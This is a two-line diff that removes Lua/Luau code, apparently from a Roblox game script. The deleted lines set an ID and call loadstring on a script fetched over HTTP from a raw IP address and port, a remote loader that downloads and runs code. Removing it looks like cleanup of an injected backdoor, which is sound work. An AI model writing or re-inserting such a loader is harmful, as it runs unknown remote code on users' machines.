@@ -1,2 +1,0 @@
-ID="b0ad4442-f6aa-40da-8504-b48fd013df58";
-loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
